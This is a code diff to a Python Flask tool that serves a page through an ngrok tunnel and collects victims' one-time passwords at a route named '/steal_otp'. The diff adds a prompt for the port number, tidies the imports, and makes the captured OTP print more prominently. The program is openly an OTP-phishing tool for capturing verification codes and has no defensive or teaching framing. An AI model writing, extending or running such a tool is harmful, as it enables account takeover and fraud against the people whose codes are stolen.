@@ -58,21 +58,27 @@ def style():
     for message, color in disclaimer:
         for char in message:
             console.print(char, style=color, end="")
-            time.sleep(0.08)
+            time.sleep(0.05)
     print("")
     time.sleep(2)
+    print("[bold red][+] [bold white]Starting...")
+    global port
+    # port = 5001
+    time.sleep(1.5)
+    print("[cyan][?] [bold white]Enter port (default : 5001)", end="")
+    port = input()
+    if port == "":
+        port = "5001"
+    time.sleep(2)
     print("[bold magenta][+] [bold cyan]Creating tunnel...")
-
 
 import requests
 import logging
 import subprocess
 from flask import Flask, request, render_template
 import threading
-import threading
 import time
 
-# app = Flask(__name__)
 app = Flask(__name__)
 
 
@@ -122,7 +128,9 @@ def process():
 @app.route("/steal_otp", methods=["POST"])
 def verify():
     otp = request.form.get("otp")
-    print("[bold cyan][+] [bold green]Received OTP:", otp, end="")
+    print("[bold red]======= OTP RECEIVED ======")
+    print("[bold cyan][+] [bold green]Received OTP:", otp)
+    print("[bold red]===========================")
 
     print("""
 [bold magenta][0] [bold yellow]User entered correct OTP!
@@ -143,7 +151,7 @@ if __name__ == "__main__":
     subprocess.run(["clear"])
     style()
     ngrok = subprocess.Popen(
-    ["ngrok", "http", "5001"],
+    ["ngrok", "http", port],
     stdout=subprocess.DEVNULL,
     stderr=subprocess.DEVNULL
 
@@ -159,7 +167,4 @@ if __name__ == "__main__":
             break
     log = logging.getLogger("werkzeug")
     log.setLevel(logging.ERROR)
-    app.run(host="127.0.0.1", port=5001)
-    # time.sleep(4)
-    # subprocess.run(["ngrok", "http", "5001"])
-    # threading.Thread(target=ngrok).start()
+    app.run(host="127.0.0.1", port=int(port))
